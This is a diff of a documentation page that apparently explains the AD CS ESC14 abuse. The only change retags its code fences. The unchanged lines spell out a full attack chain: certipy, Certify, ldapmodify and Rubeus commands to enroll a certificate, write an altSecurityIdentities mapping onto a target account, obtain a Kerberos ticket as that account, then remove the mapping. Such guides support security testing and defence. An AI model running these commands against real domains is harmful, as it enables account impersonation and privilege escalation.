@@ -42,7 +42,7 @@ This abuse is possible with the strong explicit certificate mappings `X509Issuer
 
 Obtain a certificate that meets the requirements above, for example by dumping a certificate from a computer or enrolling a new certificate as a computer:
 
-```bash
+```bash inline
 certipy req -u computername -p Passw0rd -ca corp-DC-CA -target ca.corp.local -template ESC14
 ```
 
@@ -58,25 +58,25 @@ sha1 fingerprint=f61331a504cff8cb5e60c269632c31aa3032a54a
 
 Add the explicit certificate mapping string to the target principal:
 
-```bash
+```bash inline
 echo -e "dn: CN=Target,CN=Users,DC=forestroot,DC=com\nchangetype: modify\nadd: altSecurityIdentities\naltSecurityIdentities: X509:<SHA1-PUKEY>f61331a504cff8cb5e60c269632c31aa3032a54a" | ldapmodify -x -D "CN=Attacker,CN=Users,DC=forestroot,DC=com" -w 'PWD' -h forestroot.com
 ```
 
 Verify that the mapping was added:
 
-```bash
+```bash inline
 ldapsearch -x -D "CN=Attacker,CN=Users,DC=forestroot,DC=com" -w 'PWD' -h "forestroot.com" -b "CN=Target,CN=Users,DC=forestroot,DC=com" altSecurityIdentities
 ```
 
 Request a ticket granting ticket (TGT) from the domain using the certificate:
 
-```bash
+```bash inline
 certipy auth -pfx computername.pfx -dc-ip 172.16.126.128
 ```
 
 After the abuse, remove the explicit certificate mapping string from the target principal:
 
-```bash
+```bash inline
 echo -e "dn: CN=Target,CN=Users,DC=forestroot,DC=com\nchangetype: modify\ndelete: altSecurityIdentities\naltSecurityIdentities: X509:<SHA1-PUKEY>f61331a504cff8cb5e60c269632c31aa3032a54a" | ldapmodify -x -D "CN=Attacker,CN=Users,DC=forestroot,DC=com" -w 'PWD' -h forestroot.com
 ```
 
@@ -84,13 +84,13 @@ echo -e "dn: CN=Target,CN=Users,DC=forestroot,DC=com\nchangetype: modify\ndelete
 
 Obtain a certificate that meets the requirements above, for example by dumping a certificate from a computer or enrolling a new certificate as a computer with Certify (2.0):
 
-```powershell
+```powershell inline
 Certify.exe request --ca ca01.forestroot.com\Forestroot-CA01-CA --template Machine --machine --output-pem
 ```
 
 Save the certificate as `cert.pem` and the private key as `cert.key`, then convert it to a PFX file:
 
-```powershell
+```powershell inline
 certutil.exe -MergePFX .\cert.pem .\cert.pfx
 ```
 
@@ -105,25 +105,25 @@ Cert Hash(sha1): ef9375785421d3ad286d8bdeb166f0f697266992
 
 Add the explicit certificate mapping string to the target principal:
 
-```powershell
+```powershell inline
 Add-AltSecIDMapping -DistinguishedName "CN=Target,CN=Users,DC=forestroot,DC=com" -MappingString "X509:<SHA1-PUKEY>ef9375785421d3ad286d8bdeb166f0f697266992"
 ```
 
 Verify that the mapping was added:
 
-```powershell
+```powershell inline
 Get-AltSecIDMapping -SearchBase "CN=Target,CN=Users,DC=forestroot,DC=com"
 ```
 
 Request a TGT from the domain using the target identity and the PFX-formatted certificate:
 
-```powershell
+```powershell inline
 Rubeus.exe asktgt /user:"forestroot\target" /certificate:cert.pfx /ptt
 ```
 
 After the abuse, remove the explicit certificate mapping string from the target principal:
 
-```powershell
+```powershell inline
 Remove-AltSecIDMapping -DistinguishedName "CN=Target,CN=Users,DC=forestroot,DC=com" -MappingString "X509:<SHA1-PUKEY>ef9375785421d3ad286d8bdeb166f0f697266992"
 ```
 
